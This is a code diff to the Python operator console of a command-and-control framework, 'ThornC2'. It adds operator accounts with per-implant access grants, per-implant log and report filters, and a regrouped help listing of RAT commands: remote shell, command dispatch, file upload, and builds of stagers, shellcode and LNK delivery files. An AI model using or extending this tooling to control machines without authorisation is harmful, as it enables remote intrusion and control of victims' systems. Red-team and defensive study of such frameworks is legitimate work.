@@ -154,7 +154,7 @@ def get_session():
         return None, None
     s = requests.Session()
     s.cookies.set("auth", cfg["api_key"])
-    s.verify = False
+    s.verify = True
     s.headers.update({"Accept": "application/json"})
     return s, cfg["url"].rstrip("/")
 
@@ -1044,31 +1044,112 @@ class ThornConsole(cmd.Cmd):
         if resp:
             ok("Modules reloaded from disk.")
 
+    # ── users ─────────────────────────────────────────────────────────────────
+
+    def do_users(self, arg):
+        """users  —  List all operator accounts and their implant access"""
+        s, url = self._session()
+        if not s: return
+        resp = check(s.get(f"{url}/api/users"))
+        if not resp: return
+        users = resp.json()
+        if not users:
+            info("No operator accounts yet. Use: useradd <username>")
+            return
+        rows = [
+            [cyan(u['username']), ', '.join(u.get('imp_ids', [])) or grey('none')]
+            for u in users
+        ]
+        table(rows, ["Username", "Implant IDs"], title=f"Operators  {grey(f'({len(users)})')}")
+
+    def do_useradd(self, arg):
+        """useradd <username>  —  Create a new operator account and print their API key"""
+        username = arg.strip()
+        if not username:
+            err("Usage: useradd <username>")
+            return
+        s, url = self._session()
+        if not s: return
+        resp = check(s.post(f"{url}/api/users", json={"username": username}))
+        if not resp: return
+        data = resp.json()
+        if 'error' in data:
+            err(data['error'])
+            return
+        ok(f"Operator created: {cyan(data['username'])}")
+        info(f"API key (shown once): {bold(data['api_key'])}")
+        info(f"Share with operator: config {url} {data['api_key']}")
+
+    def do_grant(self, arg):
+        """grant <username> <imp_id>  —  Give a user access to an implant ID"""
+        parts = arg.split()
+        if len(parts) != 2:
+            err("Usage: grant <username> <imp_id>")
+            return
+        username, imp_id = parts
+        s, url = self._session()
+        if not s: return
+        resp = check(s.post(f"{url}/api/users/{username}/implants", json={"imp_id": imp_id}))
+        if not resp: return
+        data = resp.json()
+        if 'error' in data:
+            err(data['error'])
+            return
+        ok(f"{cyan(username)} granted access to implant {cyan(imp_id)}")
+
+    def do_revoke(self, arg):
+        """revoke <username> <imp_id>  —  Remove a user's access to an implant ID"""
+        parts = arg.split()
+        if len(parts) != 2:
+            err("Usage: revoke <username> <imp_id>")
+            return
+        username, imp_id = parts
+        s, url = self._session()
+        if not s: return
+        resp = check(s.delete(f"{url}/api/users/{username}/implants/{imp_id}"))
+        if not resp: return
+        if resp.json().get('revoked'):
+            ok(f"{cyan(username)} access to {cyan(imp_id)} revoked.")
+        else:
+            warn(f"No access entry found for {username} / {imp_id}")
+
+    def do_userdel(self, arg):
+        """userdel <username>  —  Delete an operator account"""
+        username = arg.strip()
+        if not username:
+            err("Usage: userdel <username>")
+            return
+        s, url = self._session()
+        if not s: return
+        resp = check(s.delete(f"{url}/api/users/{username}"))
+        if not resp: return
+        if resp.json().get('deleted'):
+            ok(f"Operator {cyan(username)} deleted.")
+        else:
+            warn(f"No operator found with username '{username}'")
+
     # ── help ──────────────────────────────────────────────────────────────────
+
+    # Shown only when a rat is active
+    _RAT_CMDS = ("Active Rat", [
+        ("shell",                          "Drop into interactive shell"),
+        ('command "<cmd>" [-w] [-t <s>]',  "Dispatch a single command"),
+        ("run <#|id> [key=value ...]",     "Dispatch any module by # or ID"),
+        ("sleep <ms>",                     "Update beacon sleep interval"),
+        ("upload <local> <remote>",        "Push a file to the rat"),
+        ("die",                            "Kill the implant"),
+        ("tasks",                          "Task history"),
+        ("output <task_id>",               "Show full task output"),
+    ])
 
     # All command groups — used by both do_help and do_help_all
     _HELP_GROUPS = [
-        ("connection", "Connection", [
-            ("config <url> <api_key>",         "Save connection settings"),
-        ]),
         ("rats", "Rats", [
             ("rats",                           "List all rats"),
             ("use <# | rat_id>",               "Set active rat context"),
             ("back",                           "Clear active rat context"),
             ("info",                           "Show active rat details"),
             ("kill [# | rat_id | all]",        "Send die to implant and delete rat record"),
-        ]),
-        ("execution", "Execution", [
-            ("shell",                          "Drop into interactive shell"),
-            ('command "<cmd>" [-w] [-t <s>]',  "Dispatch a single command"),
-            ("run <#|id> [key=value ...]",     "Dispatch any module by # or ID"),
-            ("sleep <ms>",                     "Update beacon sleep interval"),
-            ("upload <local> <remote>",        "Push a file to the rat"),
-            ("die",                            "Kill the implant"),
-        ]),
-        ("tasks", "Tasks", [
-            ("tasks",                          "Task history for active rat"),
-            ("output <task_id>",               "Show full task output"),
         ]),
         ("resources", "Resources", [
             ("modules [search]",               "List available modules  (sets # index)"),
@@ -1077,7 +1158,7 @@ class ThornConsole(cmd.Cmd):
             ("stations [search]",              "List generated stations"),
             ("shellcode",                      "List shellcode files"),
         ]),
-        ("build", "Build", [
+        ("build", "Build & Generate", [
             ("build",                          "Show build config + status"),
             ("build config",                   "Edit payload config (key/IV/URL/imp_id)"),
             ("build all",                      "Full pipeline: stager + implant + donut"),
@@ -1087,13 +1168,23 @@ class ThornConsole(cmd.Cmd):
             ("build lnk",                      "Generate LNK shortcut"),
             ("build zip",                      "Build everything, package into ZIP"),
             ("build deliver",                  "Push stager to active rat via PowerShell"),
-        ]),
-        ("generate", "Generate", [
             ("generate",                       "List available generators"),
             ("generate <language>",            "Assemble implant from component snippets"),
             ("generate station <language>",    "Assemble station from component snippets"),
         ]),
+        ("logs", "Logs", [
+            ("log [--imp <id>] [--rat <id>] [--limit <n>]", "Show activity log (newest first)"),
+            ("report [--imp <id>] [filename]", "Export engagement report as markdown"),
+        ]),
+        ("users", "Users", [
+            ("users",                          "List operators and their implant access"),
+            ("useradd <username>",             "Create operator account and print API key"),
+            ("userdel <username>",             "Delete an operator account"),
+            ("grant <username> <imp_id>",      "Give a user access to an implant ID"),
+            ("revoke <username> <imp_id>",     "Remove a user's access to an implant ID"),
+        ]),
         ("system", "System", [
+            ("config <url> <api_key>",         "Save connection settings"),
             ("reload",                         "Reload modules from disk"),
             ("help all",                       "Full command reference"),
             ("exit / quit",                    "Exit the console"),
@@ -1107,12 +1198,14 @@ class ThornConsole(cmd.Cmd):
         print()
 
     def do_help(self, arg):
-        """help [section|all]  —  Show help (section: connection rats execution tasks resources build system)"""
+        """help [section|all]  —  Show help (section: rats resources build logs users system)"""
         arg = arg.strip().lower()
 
         # 'help all' → full reference
         if arg == "all":
             print()
+            if self.active_rat:
+                self._print_group(*self._RAT_CMDS)
             for _, title, cmds in self._HELP_GROUPS:
                 self._print_group(title, cmds)
             return
@@ -1128,9 +1221,11 @@ class ThornConsole(cmd.Cmd):
                     "  ".join(k for k, _, _ in self._HELP_GROUPS))
             return
 
-        # bare 'help' → compact section list
-        sections = "  ·  ".join(cyan(k) for k, _, _ in self._HELP_GROUPS)
+        # bare 'help' → show active rat commands first if in rat context, then sections
         print()
+        if self.active_rat:
+            self._print_group(*self._RAT_CMDS)
+        sections = "  ·  ".join(cyan(k) for k, _, _ in self._HELP_GROUPS)
         print(f"  {bold(orange('Sections:'))}  {sections}")
         print()
         print(f"    {pad(cyan('help <section>'), 38)}  {grey('show commands for a section')}")
@@ -1252,7 +1347,7 @@ class ThornConsole(cmd.Cmd):
     # ── log ───────────────────────────────────────────────────────────────────
 
     def do_log(self, arg):
-        """log [--rat <id>] [--limit <n>]  —  Show activity log (newest first)"""
+        """log [--rat <id>] [--imp <imp_id>] [--limit <n>]  —  Show activity log (newest first)"""
         s, url = self._session()
         if not s: return
         parts  = arg.split()
@@ -1263,6 +1358,8 @@ class ThornConsole(cmd.Cmd):
                 params['limit'] = parts[i + 1]; i += 2
             elif parts[i] == '--rat' and i + 1 < len(parts):
                 params['rat_id'] = parts[i + 1]; i += 2
+            elif parts[i] == '--imp' and i + 1 < len(parts):
+                params['imp_id'] = parts[i + 1]; i += 2
             else:
                 i += 1
         resp = check(s.get(f"{url}/api/logs", params=params))
@@ -1277,6 +1374,8 @@ class ThornConsole(cmd.Cmd):
             'TASK_COMPLETE': YELLOW,
             'RAT_KILLED':    RED,
         }
+        imp_filter = params.get('imp_id', '')
+        title_suffix = f"  {grey(f'imp={imp_filter}')}" if imp_filter else ''
         rows = []
         for e in reversed(entries):   # oldest → newest
             ev  = e.get('event', '?')
@@ -1287,17 +1386,32 @@ class ThornConsole(cmd.Cmd):
                 e.get('msg', ''),
             ])
         table(rows, ["Timestamp", "Event", "Message"],
-              title=f"Activity Log  {grey(f'({len(entries)} entries)')}")
+              title=f"Activity Log{title_suffix}  {grey(f'({len(entries)} entries)')}")
 
     # ── report ────────────────────────────────────────────────────────────────
 
     def do_report(self, arg):
-        """report [filename]  —  Export engagement report as markdown"""
+        """report [--imp <imp_id>] [filename]  —  Export engagement report as markdown"""
         s, url = self._session()
         if not s: return
+
+        # Parse --imp flag; remaining tokens become filename
+        parts    = arg.split()
+        imp_id   = None
+        filtered = []
+        i = 0
+        while i < len(parts):
+            if parts[i] == '--imp' and i + 1 < len(parts):
+                imp_id = parts[i + 1]; i += 2
+            else:
+                filtered.append(parts[i]); i += 1
+        leftover = ' '.join(filtered).strip()
+
         rats_resp = check(s.get(f"{url}/api/rats"))
         if not rats_resp: return
         rats = rats_resp.json()
+        if imp_id:
+            rats = [r for r in rats if r.get('imp_id') == imp_id]
         if not rats:
             warn("No rats to include in report.")
             return
@@ -1308,7 +1422,7 @@ class ThornConsole(cmd.Cmd):
             rat_tasks[rat['id']] = t_resp.json() if t_resp else []
 
         now      = datetime.now()
-        filename = arg.strip() or f"thorn_report_{now.strftime('%Y%m%d_%H%M%S')}.md"
+        filename = leftover or f"thorn_report_{now.strftime('%Y%m%d_%H%M%S')}.md"
         out_dir  = Path("reports")
         out_dir.mkdir(exist_ok=True)
         out_path = out_dir / filename
@@ -1321,6 +1435,8 @@ class ThornConsole(cmd.Cmd):
         md.append("# ThornC2 Engagement Report")
         md.append("")
         md.append(f"**Generated:** {now.strftime('%Y-%m-%d %H:%M:%S')}")
+        if imp_id:
+            md.append(f"**Implant ID:** `{imp_id}`")
         md.append("")
 
         total     = sum(len(v) for v in rat_tasks.values())
